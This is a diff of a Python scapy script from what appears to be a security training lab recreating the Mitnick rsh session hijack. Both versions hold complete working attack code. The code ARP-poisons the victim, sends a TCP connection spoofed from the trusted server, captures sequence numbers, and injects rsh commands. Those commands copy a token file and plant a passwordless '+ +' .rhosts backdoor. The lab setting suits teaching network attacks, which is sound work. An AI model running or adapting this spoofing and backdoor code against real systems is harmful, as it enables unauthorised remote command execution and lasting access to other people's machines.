@@ -1,55 +1,17 @@
 {% raw %}#!/usr/bin/env python3
-"""
-Mitnick Attack - session hijack (ready to run)
-==============================================
-You do NOT need to write any code. The attack is fully implemented below.
-
-    >>> The ONLY thing you must change is STDERR_PORT (next block). <<<
-
-How to use:
-  1. Read your unique port:   cat /home/trainee/mitnick/your_port.txt
-  2. Put that number in STDERR_PORT below.
-  3. Run it:                  sudo python3 hijack_skeleton.py
-  4. Verify:                  rsh -l seed 10.9.0.5 cat /tmp/hijack_proof.txt
-
-Preconditions (from the earlier levels):
-  - seed/.rhosts trust set up on x-terminal (Level 3)
-  - trusted-server (10.9.0.6) taken offline (Level 5)
-"""
-
-# =====================================================================
-#   STUDENT: EDIT THIS ONE VALUE, THEN RUN THE SCRIPT
-# =====================================================================
-STDERR_PORT = 0        # <-- replace 0 with YOUR number from your_port.txt
-
-# (Optional) the two commands the attack runs. You may leave these as-is.
-PROOF_COMMAND    = 'cat /home/seed/.hijack_token > /tmp/hijack_proof.txt'
-BACKDOOR_COMMAND = 'echo "+ +" > .rhosts'
-# =====================================================================
-#   Do not change anything below this line.
-# =====================================================================
-
 import logging, sys, time
-logging.disable(logging.CRITICAL)      # mute scapy's harmless import-time noise
+logging.getLogger("scapy").setLevel(logging.CRITICAL)   # hide the TLS-load noise
 from scapy.all import (IP, TCP, Raw, Ether, ARP, send, sendp, AsyncSniffer,
                        get_if_list, get_if_addr, get_if_hwaddr, getmacbyip, conf)
-logging.disable(logging.NOTSET)        # restore normal logging
 
-X_TERMINAL      = "10.9.0.5"    # victim, runs rshd on 514
-TRUSTED_SERVER  = "10.9.0.6"    # host we impersonate
+X_TERMINAL      = "10.9.0.5"
+TRUSTED_SERVER  = "10.9.0.6"
 RSH_PORT        = 514
 CLIENT_SRC_PORT = 1023
 CLIENT_ISN      = 1000
 STDERR_ISN      = 2000
-SNIFF_TIMEOUT   = 10
-
-if STDERR_PORT == 0:
-    sys.exit("[!] Set STDERR_PORT first. Run:  cat /home/trainee/mitnick/your_port.txt\n"
-             "    then put that number at the top of this script.")
-
 
 def lan_iface():
-    """Find the NIC on the 10.9.0.0/24 lab network (attacker is 10.9.0.10)."""
     for i in get_if_list():
         try:
             if get_if_addr(i) == "10.9.0.10":
@@ -58,119 +20,65 @@ def lan_iface():
             pass
     return conf.iface
 
-
 IFACE = lan_iface()
 conf.iface = IFACE
-print("[*] LAN interface :", IFACE)
-print("[*] STDERR_PORT   :", STDERR_PORT)
+print(f"[*] Using LAN interface: {IFACE}")
+
+# read the per-sandbox stderr port
+with open("/home/trainee/mitnick/your_port.txt") as f:
+    STDERR_PORT = int(f.read().strip())
+print(f"[*] STDERR_PORT = {STDERR_PORT}")
 
 XT_MAC = getmacbyip(X_TERMINAL)
 MY_MAC = get_if_hwaddr(IFACE)
 if not XT_MAC:
-    sys.exit("[!] Could not resolve x-terminal (10.9.0.5). Is it up?")
-
-
-def start_arp_responder():
-    """Answer x-terminal's 'who-has 10.9.0.6' with OUR mac. A SOLICITED reply
-    installs the entry even on a cold cache (unlike an unsolicited one), so
-    x-terminal reliably sends the SYN-ACK / stderr SYN back to us."""
-    def _reply(p):
-        try:
-            if ARP in p and p[ARP].op == 1 and p[ARP].pdst == TRUSTED_SERVER:
-                sendp(Ether(dst=p[Ether].src) / ARP(op=2, psrc=TRUSTED_SERVER,
-                      hwsrc=MY_MAC, pdst=p[ARP].psrc, hwdst=p[Ether].src),
-                      iface=IFACE, verbose=False)
-        except Exception:
-            pass
-    r = AsyncSniffer(iface=IFACE, store=False,
-        lfilter=lambda p: ARP in p and p[ARP].op == 1 and p[ARP].pdst == TRUSTED_SERVER,
-        prn=_reply)
-    r.start()
-    return r
-
+    print("[!] Could not resolve x-terminal's MAC. Is 10.9.0.5 up?"); sys.exit(1)
 
 def poison():
-    """Unsolicited poison (updates x-terminal's entry if it already has one)."""
-    sendp(Ether(dst=XT_MAC) / ARP(op=2, psrc=TRUSTED_SERVER, hwsrc=MY_MAC,
-          pdst=X_TERMINAL, hwdst=XT_MAC), iface=IFACE, count=3, verbose=False)
+    # Tell x-terminal that 10.9.0.6 is at MY mac, so its replies come to me.
+    sendp(Ether(dst=XT_MAC)/ARP(op=2, psrc=TRUSTED_SERVER, hwsrc=MY_MAC,
+          pdst=X_TERMINAL, hwdst=XT_MAC), iface=IFACE, count=5, verbose=False)
 
-
-def grab(sniffer):
-    """Wait up to SNIFF_TIMEOUT for the sniffer's one packet, then stop it.
-    (This scapy's AsyncSniffer takes the timeout on join(), not in __init__.)"""
-    sniffer.join(timeout=SNIFF_TIMEOUT)
-    try:
-        sniffer.stop()
-    except Exception:
-        pass
-    return sniffer.results
-
-
-def hijack(command):
-    print("\n[*] Forging rsh to run on x-terminal:", repr(command))
+def run(command):
+    print(f"\n[*] Hijacking rsh to run: {command!r}")
     poison()
     ipc = IP(src=TRUSTED_SERVER, dst=X_TERMINAL)
 
-    # Arm the SYN-ACK sniffer BEFORE sending the SYN.
-    synack = AsyncSniffer(iface=IFACE, count=1,
-        lfilter=lambda p: (IP in p and TCP in p and p[IP].src == X_TERMINAL
-                           and p[IP].dst == TRUSTED_SERVER
-                           and p[TCP].sport == RSH_PORT and p[TCP].flags == "SA"))
+    synack = AsyncSniffer(iface=IFACE, count=1, timeout=10,
+        lfilter=lambda p: (p.haslayer(TCP) and p[IP].src==X_TERMINAL
+                           and p[IP].dst==TRUSTED_SERVER
+                           and p[TCP].sport==RSH_PORT and p[TCP].flags=="SA"))
     synack.start(); time.sleep(0.3)
-
-    # 1) spoofed SYN  (10.9.0.6:1023 -> 10.9.0.5:514)
-    send(ipc / TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="S", seq=CLIENT_ISN),
-         verbose=False)
-
-    pk = grab(synack)
+    send(ipc/TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="S", seq=CLIENT_ISN), verbose=False)
+    pk = synack.join()
     if not pk:
-        print("[!] No SYN-ACK captured - spoofing blocked (Neutron port security?).")
-        return False
+        print("[!] No SYN-ACK captured. Spoofing/delivery still broken."); return False
     server_isn = pk[0][TCP].seq
-    print("[+] Captured SYN-ACK, server ISN =", server_isn)
+    print(f"[+] server ISN = {server_isn}")
 
-    # Arm the stderr-SYN sniffer BEFORE sending the data packet.
-    stderr = AsyncSniffer(iface=IFACE, count=1,
-        lfilter=lambda p: (IP in p and TCP in p and p[IP].src == X_TERMINAL
-                           and p[TCP].dport == STDERR_PORT and p[TCP].flags == "S"))
+    stderr = AsyncSniffer(iface=IFACE, count=1, timeout=10,
+        lfilter=lambda p: (p.haslayer(TCP) and p[IP].src==X_TERMINAL
+                           and p[TCP].dport==STDERR_PORT and p[TCP].flags=="S"))
     stderr.start(); time.sleep(0.3)
 
-    # 2) complete the handshake, then push the rsh payload
-    send(ipc / TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="A",
-                   seq=CLIENT_ISN + 1, ack=server_isn + 1), verbose=False)
-    payload = (str(STDERR_PORT) + "\x00seed\x00seed\x00" + command + "\x00").encode()
-    send(ipc / TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="PA",
-                   seq=CLIENT_ISN + 1, ack=server_isn + 1) / Raw(load=payload),
-         verbose=False)
+    send(ipc/TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="A",
+                 seq=CLIENT_ISN+1, ack=server_isn+1), verbose=False)
+    payload = f"{STDERR_PORT}\x00seed\x00seed\x00{command}\x00".encode()
+    send(ipc/TCP(sport=CLIENT_SRC_PORT, dport=RSH_PORT, flags="PA",
+                 seq=CLIENT_ISN+1, ack=server_isn+1)/Raw(load=payload), verbose=False)
     print("[+] Sent ACK + rsh payload")
 
-    # 3) answer x-terminal's second (stderr) connection so the command runs
-    s = grab(stderr)
+    s = stderr.join()
     if not s:
-        print("[!] No stderr connection seen - the command may not have run.")
-        return False
+        print("[!] No stderr SYN seen - command likely did NOT run."); return False
     xs, xi = s[0][TCP].sport, s[0][TCP].seq
-    send(IP(src=TRUSTED_SERVER, dst=X_TERMINAL) / TCP(sport=STDERR_PORT, dport=xs,
-         flags="SA", seq=STDERR_ISN, ack=xi + 1), verbose=False)
-    print("[+] Completed stderr connection -> command executed on x-terminal")
-    time.sleep(1)
-    return True
-
+    send(IP(src=TRUSTED_SERVER, dst=X_TERMINAL)/TCP(sport=STDERR_PORT, dport=xs,
+         flags="SA", seq=STDERR_ISN, ack=xi+1), verbose=False)
+    print(f"[+] Completed stderr connection to {X_TERMINAL}:{xs}  --> command ran")
+    time.sleep(1); return True
 
 if __name__ == "__main__":
-    responder = start_arp_responder()     # keeps x-terminal pointing 10.9.0.6 at us
-    print("[*] ARP responder active for", TRUSTED_SERVER)
-    time.sleep(0.5)
-    try:
-        ok1 = hijack(PROOF_COMMAND)       # prove code execution + stage the flag
-        ok2 = hijack(BACKDOOR_COMMAND)    # plant the permanent passwordless backdoor
-    finally:
-        try:
-            responder.stop()
-        except Exception:
-            pass
-    print("\n[*] hijack proof :", "OK" if ok1 else "FAILED")
-    print("[*] backdoor     :", "OK" if ok2 else "FAILED")
-    print("[*] Now, from attacker, read your flag back through the backdoor:")
-    print("      rsh -l seed 10.9.0.5 cat /tmp/hijack_proof.txt")
+    run('cat /home/seed/.hijack_token > /tmp/hijack_proof.txt')
+    run('echo "+ +" > .rhosts')
+    print("\n[*] Done. Verify:  rsh -l seed 10.9.0.5 cat /tmp/hijack_proof.txt")
 {% endraw %}
